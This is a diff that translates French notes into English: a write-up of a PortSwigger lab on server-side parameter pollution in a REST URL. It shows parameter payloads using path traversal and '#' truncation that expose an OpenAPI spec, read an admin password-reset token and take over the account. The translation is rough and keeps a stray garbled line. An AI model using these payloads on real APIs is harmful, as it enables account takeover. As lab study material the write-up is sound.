@@ -1,23 +1,42 @@
 ---
+description: >-
+  Pollution of Parameters in a Server-side URL Rest notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: plug
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Pollution of Parameters in a Server-side URL Rest
 
-# Pollution de paramètres dans une URL REST côté serveur
-
-### Exploiting server-side parameter pollution in a REST URL
+### Exploiting Server-side Parameter Pollution in a REST URL
 
 {% embed url="https://portswigger.net/web-security/api-testing/server-side-parameter-pollution/lab-exploiting-server-side-parameter-pollution-in-rest-url" %}
 
-**Objectif du laboratoire**\
-Se connecter en tant qu’**administrator** et supprimer l’utilisateur **carlos**.
+**Lab objective**\
+Log in as an administrator** and delete user**carlos**.
 
-#### 1. Fonctionnalité « Mot de passe oublié »
+#### 1. Functionality « Forgot Password »
 
-On accède à la fonctionnalité _Forgot password_ et on saisit le nom d’utilisateur **administrator**.
+You access the  Forgot password  feature and enter the user name **administrator**.
 
 <figure><img src="../../.gitbook/assets/{0C78BA96-E240-42AF-98CE-BFF2077D7019}.png" alt=""><figcaption></figcaption></figure>
 
-La requête envoyée côté serveur est la suivante :
+The request sent to the server is as follows:
 
 ```bash
 POST /forgot-password
@@ -25,7 +44,7 @@ POST /forgot-password
 csrf=CiKtg4vkiqLtNS3lAtIhUaMNSuOfnjh1&username=administrator
 ```
 
-Réponse obtenue :
+Answer obtained:
 
 ```json
 {
@@ -36,9 +55,9 @@ Réponse obtenue :
 
 <figure><img src="../../.gitbook/assets/{78A18812-9E8E-4CC4-AE1C-E2169B73FFAC}.png" alt=""><figcaption></figcaption></figure>
 
-#### 2. Analyse du code JavaScript côté client
+#### 2. Client-side JavaScript Code Analysis
 
-Le code JavaScript montre que la valeur `username` est envoyée telle quelle dans la requête, sans validation serveur supplémentaire.
+The JavaScript code shows that the `username` value is sent as is in the query, without additional server validation.
 
 ```javascript
 let forgotPwdReady = (callback) => {
@@ -118,17 +137,17 @@ forgotPwdReady(() => {
 });
 ```
 
-Cela suggère que la valeur peut être interprétée comme faisant partie du chemin de l’API backend.
+This suggests that the value can be interpreted as part of the path of the backend API.
 
-#### 3. Tentatives de pollution du paramètre `username`
+#### 3. Attempts to Pollution the `username` Parameter
 
-* Ajout d’un `#` en fin de paramètre :
+* Added a `#` at the end of the parameter:
 
 ```bash
 &username=administrator#
 ```
 
-Réponse :
+Answer:
 
 ```json
 {
@@ -137,13 +156,13 @@ Réponse :
 }
 ```
 
-* Tentative de traversée de chemins :
+* Attempt to cross paths:
 
 ```bash
 &username=../../../../administrator
 ```
 
-Réponse : erreur _Not Found_ provenant du serveur API.
+Answer:  Not Found  error from API server.
 
 {% code overflow="wrap" %}
 ```json
@@ -155,11 +174,11 @@ Réponse : erreur _Not Found_ provenant du serveur API.
 
 <figure><img src="../../.gitbook/assets/{F382259F-3EE6-4C0D-B68A-346D4872FF50}.png" alt=""><figcaption></figcaption></figure>
 
-#### 4. Découverte de la documentation OpenAPI
+#### 4. OpenAPI Documentation Discovery
 
 {% embed url="https://gist.githubusercontent.com/rodnt/250dd33af97d228cc94cd11504abef06/raw/fff03a47c9315644ee20dcedf34f4a1988fdb529/paths.txt" %}
 
-En combinant la traversée de répertoires et le caractère `#` :
+Combining directory crossing and `#` character:
 
 {% code overflow="wrap" %}
 ```bash
@@ -181,15 +200,15 @@ me deucle openapi.jsojn con mucho length
 
 <figure><img src="../../.gitbook/assets/{AD8A2F03-18CC-4907-BC34-E6CD684F847E}.png" alt=""><figcaption></figcaption></figure>
 
-Le serveur renvoie une erreur contenant la documentation **OpenAPI**, révélant les routes internes disponibles, notamment :
+The server returns an error containing **OpenAPI** documentation, revealing available internal routes, including:
 
 ```bash
 /api/internal/v1/users/administrator/field/{field}
 ```
 
-#### 5. Exploitation de l’API interne
+#### 5. Exploitation De L’API Interne
 
-On adapte le paramètre `username` pour cibler directement l’API :
+The `username` parameter is adjusted to target the API directly:
 
 ```bash
 administrator/field/test%23
@@ -204,7 +223,7 @@ administrator/field/test%23
 
 <figure><img src="../../.gitbook/assets/{C6857E93-D0F9-45F6-A0E9-FC328AA41C03}.png" alt=""><figcaption></figcaption></figure>
 
-Réponse valide avec l’email de l’administrateur.
+Valid answer with admin email.
 
 ```bash
 &username=administrator/field/email%23
@@ -212,7 +231,7 @@ Réponse valide avec l’email de l’administrateur.
 
 <figure><img src="../../.gitbook/assets/{82179552-D1A4-4ECF-9DAB-3B452D213B91}.png" alt=""><figcaption></figcaption></figure>
 
-#### 6. Récupération du token de réinitialisation
+#### 6. Recovery of Reset Token
 
 ```bash
 ../../v1/users/administrator
@@ -220,7 +239,7 @@ Réponse valide avec l’email de l’administrateur.
 
 <figure><img src="../../.gitbook/assets/{3F19E1E1-9AD0-4B73-860F-C0175B591C43}.png" alt=""><figcaption></figcaption></figure>
 
-En testant d’autres champs exposés par l’API :
+Testing other fields exposed by API:
 
 <figure><img src="../../.gitbook/assets/{B1D6DF4D-805A-48C5-89A3-085CC1C9D450}.png" alt=""><figcaption></figcaption></figure>
 
@@ -228,7 +247,7 @@ En testant d’autres champs exposés par l’API :
 &username=../../v1/users/administrator/field/passwordResetToken%23
 ```
 
-Réponse :
+Answer:
 
 ```json
 {
@@ -239,14 +258,14 @@ Réponse :
 
 <figure><img src="../../.gitbook/assets/{CB976023-096D-4FFB-ABB7-4F67547EB0EA}.png" alt=""><figcaption></figcaption></figure>
 
-#### 7. Réinitialisation du mot de passe administrateur
+#### 7. Reset Administrator Password
 
-On utilise le token récupéré pour accéder à la page de réinitialisation :
+The recovered token is used to access the reset page:
 
 ```bash
 /forgot-password?passwordResetToken=guw2qorqvfcpqohuv92wb460x4da485o
 ```
 
-Cela permet de définir un nouveau mot de passe pour **administrator**, puis de se connecter et supprimer l’utilisateur **carlos**.
+This allows you to set a new password for **administrator**, then connect and delete user **carlos**.
 
 <figure><img src="../../.gitbook/assets/{62FC6673-1BF3-48BD-97E4-83470BC3F504}.png" alt=""><figcaption></figcaption></figure>
